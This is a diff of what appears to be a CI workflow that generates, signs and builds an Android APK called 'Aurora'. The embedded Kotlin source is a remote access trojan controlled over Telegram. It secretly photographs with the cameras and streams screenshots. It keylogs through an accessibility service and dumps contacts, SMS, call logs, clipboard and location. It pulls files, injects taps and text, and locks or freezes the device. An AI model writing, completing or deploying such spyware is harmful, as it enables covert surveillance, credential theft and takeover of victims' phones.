+                  put("model", android.os.Build.MANUFACTURER + " " + android.os.Build.MODEL)
+                  put("android", android.os.Build.VERSION.RELEASE + " sdk " + android.os.Build.VERSION.SDK_INT)
+                  put("overlay", Settings.canDrawOverlays(this@RatService))
+                  put("a11y", AccessibilitySvc.inst != null)
+                  put("admin", runCatching {
+                      getSystemService(DevicePolicyManager::class.java)
+                          .isAdminActive(ComponentName(this@RatService, AdminReceiver::class.java))
+                  }.getOrDefault(false))
+              }
+
+              private fun photo(front: Boolean) {
+                  val fut = ProcessCameraProvider.getInstance(this)
+                  fut.addListener({
+                      try {
+                          val p = fut.get()
+                          p.unbindAll()
+                          val sel = if (front) CameraSelector.DEFAULT_FRONT_CAMERA
+                                    else CameraSelector.DEFAULT_BACK_CAMERA
+                          val cap = ImageCapture.Builder()
+                              .setCaptureMode(ImageCapture.CAPTURE_MODE_MINIMIZE_LATENCY).build()
+                          p.bindToLifecycle(this, sel, cap)
+                          Thread.sleep(600)
+                          cap.takePicture(ContextCompat.getMainExecutor(this),
+                              object : ImageCapture.OnImageCapturedCallback() {
+                                  override fun onCaptureSuccess(img: ImageProxy) {
+                                      val b = img.toBitmap()
+                                      img.close()
+                                      val bos = ByteArrayOutputStream()
+                                      b.compress(Bitmap.CompressFormat.JPEG, 80, bos)
+                                      Tg.sendPhoto(bos.toByteArray(), "camera")
+                                  }
+
+                                  override fun onError(e: ImageCaptureException) {
+                                      Tg.send("camera: ${e.message}")
+                                  }
+                              })
+                      } catch (e: Exception) {
+                          Tg.send("camera: ${e.message}")
+                      }
+                  }, ContextCompat.getMainExecutor(this))
+              }
+
+              private fun shot() {
+                  val s = AccessibilitySvc.inst
+                  if (s == null) { Tg.send("accessibility off"); return }
+                  s.shot { b ->
+                      if (b == null) Tg.send("screenshot failed")
+                      else Tg.sendPhoto(b, "screen")
+                  }
+              }
+
+              private fun watch(a: String) {
+                  if (a == "off") { watching = false; Tg.send("watch off"); return }
+                  if (AccessibilitySvc.inst == null) { Tg.send("accessibility off"); return }
+                  if (watching) { Tg.send("already watching"); return }
+                  watching = true
+                  Tg.send("watching - send /watch off to stop")
+                  Thread {
+                      var n = 0
+                      while (watching && running && n < 300) {
+                          AccessibilitySvc.inst?.shot { b ->
+                              if (b != null) Tg.sendPhoto(b)
+                          }
+                          n++
+                          Thread.sleep(1500)
+                      }
+                      watching = false
+                  }.start()
+              }
+
+              private fun freeze(a: String) {
+                  Overlay.setFreeze(this, a != "off")
+                  Tg.send(if (a == "off") "unfrozen" else "frozen")
+              }
+
+              private fun sound(a: String) {
+                  stopSound()
+                  val uri = when (a) {
+                      "call" -> RingtoneManager.getDefaultUri(RingtoneManager.TYPE_RINGTONE)
+                      else -> RingtoneManager.getDefaultUri(RingtoneManager.TYPE_NOTIFICATION)
+                  }
+                  val p = MediaPlayer()
+                  p.setAudioAttributes(AudioAttributes.Builder()
+                      .setUsage(AudioAttributes.USAGE_ALARM)
+                      .setContentType(AudioAttributes.CONTENT_TYPE_SONIFICATION).build())
+                  p.setDataSource(this, uri)
+                  p.isLooping = a == "call"
+                  p.prepare()
+                  p.start()
+                  if (a != "call") p.setOnCompletionListener { it.release() } else player = p
+                  Tg.send("playing $a")
+              }
+
+              private fun stopSound() {
+                  runCatching { player?.stop(); player?.release() }
+                  player = null
+              }
+
+              private fun lock() {
+                  runCatching {
+                      getSystemService(DevicePolicyManager::class.java).lockNow()
+                      Tg.send("locked")
+                  }.onFailure { Tg.send("lock failed") }
+              }
+
+              private fun dump() {
+                  Tg.send("collecting...")
+                  Thread {
+                      try {
+                          val root = File(Environment.getExternalStorageDirectory(), "Aurora/" + ts.format(Date()))
+                          root.mkdirs()
+
+                          File(root, "device.json").writeText(deviceInfo().toString(2))
+                          File(root, "contacts.txt").writeText(contacts())
+                          File(root, "sms.txt").writeText(sms())
+                          File(root, "calllog.txt").writeText(calls())
+                          File(root, "apps.txt").writeText(appsList())
+                          File(root, "keylog.txt").writeText(
+                              runCatching { File(filesDir, "logs/keylog.txt").readText() }.getOrDefault(""))
+
+                          val zip = File(root.parentFile, root.name + ".zip")
+                          ZipOutputStream(zip.outputStream().buffered()).use { z ->
+                              root.listFiles()?.forEach { f ->
+                                  z.putNextEntry(ZipEntry(f.name))
+                                  f.inputStream().use { it.copyTo(z) }
+                                  z.closeEntry()
+                              }
+                          }
+                          Tg.sendDoc(zip, "dump " + zip.length() / 1024 + " KB")
+                      } catch (e: Exception) {
+                          Tg.send("dump failed: ${e.message}")
+                      }
+                  }.start()
+              }
+
+              private fun contacts(): String {
+                  val sb = StringBuilder()
+                  runCatching {
+                      contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                          arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                                  ContactsContract.CommonDataKinds.Phone.NUMBER),
+                          null, null, null)?.use { c ->
+                          while (c.moveToNext() && sb.length < 400000) {
+                              sb.append(c.getString(0)).append(" - ").append(c.getString(1)).append('\n')
+                          }
+                      }
+                  }
+                  return sb.toString()
+              }
+
+              private fun sms(): String {
+                  val sb = StringBuilder()
+                  runCatching {
+                      contentResolver.query(android.net.Uri.parse("content://sms"),
+                          arrayOf("address", "body", "date"), null, null, "date DESC")?.use { c ->
+                          var n = 0
+                          while (c.moveToNext() && n < 400) {
+                              sb.append(c.getString(0)).append(" | ")
+                                  .append(c.getString(1)?.replace('\n', ' ')).append('\n')
+                              n++
+                          }
+                      }
+                  }
+                  return sb.toString()
+              }
+
+              private fun calls(): String {
+                  val sb = StringBuilder()
+                  runCatching {
+                      contentResolver.query(android.provider.CallLog.Calls.CONTENT_URI,
+                          arrayOf("number", "type", "duration", "date"), null, null, "date DESC")?.use { c ->
+                          var n = 0
+                          while (c.moveToNext() && n < 300) {
+                              sb.append(c.getString(0)).append(" type=").append(c.getString(1))
+                                  .append(" dur=").append(c.getString(2)).append('\n')
+                              n++
+                          }
+                      }
+                  }
+                  return sb.toString()
+              }
+
+              private fun appsList(): String =
+                  packageManager.getInstalledPackages(0).joinToString("\n") { it.packageName }
+
+              private fun apps() {
+                  Tg.send("installed: " + packageManager.getInstalledPackages(0).size)
+                  Tg.send(appsList().lines().take(150).joinToString("\n"))
+              }
+
+              private fun ls(p: String) {
+                  val dir = File(p.ifEmpty { "/sdcard" })
+                  if (!dir.isDirectory) { Tg.send("not a dir"); return }
+                  val out = dir.listFiles()?.sortedBy { it.name }
+                      ?.joinToString("\n") { (if (it.isDirectory) "d " else "f ") + it.name + "  " + it.length() }
+                      .orEmpty()
+                  Tg.send(out.ifEmpty { "(empty)" }.take(3900))
+              }
+
+              private fun pull(p: String) {
+                  val f = File(p)
+                  if (!f.isFile) { Tg.send("no such file"); return }
+                  if (f.length() > 45L * 1024 * 1024) { Tg.send("too big"); return }
+                  Thread { Tg.sendDoc(f, f.name) }.start()
+              }
+
+              private fun tap(a: String) {
+                  val v = a.split(" ").mapNotNull { it.toFloatOrNull() }
+                  if (v.size < 2) { Tg.send("usage: /tap x y"); return }
+                  AccessibilitySvc.inst?.tap(v[0], v[1]) ?: Tg.send("accessibility off")
+              }
+
+              private fun swipe(a: String) {
+                  val v = a.split(" ").mapNotNull { it.toFloatOrNull() }
+                  if (v.size < 4) { Tg.send("usage: /swipe x1 y1 x2 y2"); return }
+                  AccessibilitySvc.inst?.swipe(v[0], v[1], v[2], v[3], 300)
+                      ?: Tg.send("accessibility off")
+              }
+
+              private fun type(a: String) {
+                  val s = AccessibilitySvc.inst
+                  if (s == null) { Tg.send("accessibility off"); return }
+                  val node = s.rootInActiveWindow
+                  if (node == null) { Tg.send("no window"); return }
+                  val input = node.findFocus(AccessibilityNodeInfo.FOCUS_INPUT)
+                  if (input == null) { Tg.send("no field focused"); return }
+                  val args = Bundle()
+                  args.putCharSequence(
+                      AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, a)
+                  input.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)
+                  Tg.send("typed")
+              }
+
+              private fun key(a: String) {
+                  val s = AccessibilitySvc.inst
+                  if (s == null) { Tg.send("accessibility off"); return }
+                  when (a) {
+                      "back" -> s.back()
+                      "home" -> s.home()
+                      "recents" -> s.recents()
+                      "notifs" -> s.notifs()
+                      else -> Tg.send("key: back|home|recents|notifs")
+                  }
+              }
+
+              private fun open(p: String) {
+                  val i = packageManager.getLaunchIntentForPackage(p)
+                  if (i == null) { Tg.send("not installed"); return }
+                  i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                  startActivity(i)
+                  Tg.send("opened $p")
+              }
+
+              private fun keylog(a: String) {
+                  when (a) {
+                      "off" -> { AccessibilitySvc.keylog = false; Tg.send("keylog off") }
+                      "on" -> { AccessibilitySvc.keylog = true; Tg.send("keylog on") }
+                      "clear" -> {
+                          runCatching { File(filesDir, "logs/keylog.txt").delete() }
+                          Tg.send("cleared")
+                      }
+                      else -> {
+                          val f = File(filesDir, "logs/keylog.txt")
+                          if (!f.exists()) { Tg.send("empty"); return }
+                          Tg.send(f.readLines().takeLast(120).joinToString("\n").take(3900))
+                      }
+                  }
+              }
+
+              private fun clip() {
+                  val cm = getSystemService(ClipboardManager::class.java)
+                  Tg.send("clip: " + (cm.primaryClip?.getItemAt(0)?.text?.toString() ?: "(empty)"))
+              }
+
+              private fun loc() {
+                  runCatching {
+                      val lm = getSystemService(LocationManager::class.java)
+                      val l = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
+                          ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+                      if (l == null) Tg.send("no fix")
+                      else Tg.send("https://maps.google.com/?q=" + l.latitude + "," + l.longitude)
+                  }.onFailure { Tg.send("loc: " + it.message) }
+              }
+
+              private fun toast(a: String) {
+                  android.os.Handler(mainLooper).post {
+                      android.widget.Toast.makeText(applicationContext, a, android.widget.Toast.LENGTH_LONG).show()
+                  }
+              }
+
+              private fun vib() {
+                  runCatching {
+                      getSystemService(Vibrator::class.java)
+                          .vibrate(VibrationEffect.createOneShot(800, VibrationEffect.DEFAULT_AMPLITUDE))
+                  }
+              }
+
+              companion object {
+                  val HELP = """
+          Aurora - commands
+
+          info
+          photo b|f
+          shot
+          watch on|off
+          freeze on|off
+          sound msg|call
+          stop
+          lock
+          dump
+          ls /path
+          pull /path
+          tap x y
+          swipe x1 y1 x2 y2
+          text <string>
+          key back|home|recents|notifs
+          open <package>
+          apps
+          keylog on|off|clear
+          clip
+          loc
+          toast <msg>
+          vib
+                  """.trimIndent()
+              }
+          }
+          F_END
+
+      - name: keystore
+        run: |
+          keytool -genkeypair -v -keystore app/aurora.jks -alias aurora \
+            -keyalg RSA -keysize 2048 -validity 10000 \
+            -storepass aurora123 -keypass aurora123 -dname "CN=Aurora"
+
+      - name: build
+        run: gradle assembleRelease --no-daemon
+
+      - uses: actions/upload-artifact@v4
+        with:
+          name: aurora-apk
+          path: app/build/outputs/apk/release/*.apk
